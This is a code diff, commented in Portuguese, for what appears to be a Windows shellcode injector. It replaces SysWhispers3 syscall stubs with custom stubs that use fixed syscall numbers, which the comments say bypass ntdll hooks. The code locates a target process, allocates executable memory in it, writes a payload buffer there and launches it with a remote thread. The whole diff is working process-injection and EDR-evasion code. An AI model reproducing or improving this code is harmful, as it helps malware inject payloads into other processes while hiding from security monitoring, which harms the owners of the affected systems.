@@ -9,6 +9,14 @@
 
 #include "syscalls.h"   // stubs de syscall direta (SysWhispers3) - contornam os hooks da ntdll
 
+// Stubs proprios com SSN FIXO (imm32) - sem hash, sem ler ntdll. Ver src/hv_syscalls.asm.
+extern "C" {
+NTSTATUS HvNtAllocateVirtualMemory(HANDLE, PVOID*, ULONG_PTR, PSIZE_T, ULONG, ULONG);
+NTSTATUS HvNtWriteVirtualMemory(HANDLE, PVOID, PVOID, ULONG_PTR, PULONG_PTR);
+NTSTATUS HvNtProtectVirtualMemory(HANDLE, PVOID*, PSIZE_T, ULONG, PULONG);
+NTSTATUS HvNtCreateThreadEx(PHANDLE, ACCESS_MASK, PVOID, HANDLE, PVOID, PVOID, ULONG, ULONG_PTR, SIZE_T, SIZE_T, PVOID);
+}
+
 static DWORD find_pid(const char* name) {
     HANDLE snap = CreateToolhelp32Snapshot(TH32CS_SNAPPROCESS, 0);
     if (snap == INVALID_HANDLE_VALUE) return 0;
@@ -59,17 +67,17 @@ int main(int argc, char** argv) {
 
         SIZE_T scsz = (SIZE_T)sz + 0x1000;
         void* sc = NULL;
-        NTSTATUS st = Sw3NtAllocateVirtualMemory(h, &sc, 0, &scsz, MEM_COMMIT | MEM_RESERVE, PAGE_EXECUTE_READWRITE);
+        NTSTATUS st = HvNtAllocateVirtualMemory(h, &sc, 0, &scsz, MEM_COMMIT | MEM_RESERVE, PAGE_EXECUTE_READWRITE);
         if (st < 0 || !sc) { printf("FAIL: Sw3NtAllocateVirtualMemory status=0x%lX\n", (unsigned long)st); free(buf); CloseHandle(h); return 1; }
         ULONG_PTR wrote2 = 0;
-        st = Sw3NtWriteVirtualMemory(h, sc, buf, (ULONG_PTR)sz, &wrote2);
+        st = HvNtWriteVirtualMemory(h, sc, buf, (ULONG_PTR)sz, &wrote2);
         if (st < 0 || wrote2 != (ULONG_PTR)sz) {
             printf("FAIL: Sw3NtWriteVirtualMemory status=0x%lX wrote=%llu\n", (unsigned long)st, (unsigned long long)wrote2);
             free(buf); CloseHandle(h); return 1;
         }
         free(buf);
         HANDLE th2 = NULL;
-        st = Sw3NtCreateThreadEx(&th2, THREAD_ALL_ACCESS, NULL, h, sc, NULL, 0, 0, 0, 0, NULL);
+        st = HvNtCreateThreadEx(&th2, THREAD_ALL_ACCESS, NULL, h, sc, NULL, 0, 0, 0, 0, NULL);
         if (st < 0 || !th2) { printf("FAIL: Sw3NtCreateThreadEx status=0x%lX\n", (unsigned long)st); CloseHandle(h); return 1; }
         WaitForSingleObject(th2, 30000);
         DWORD code2 = 0;
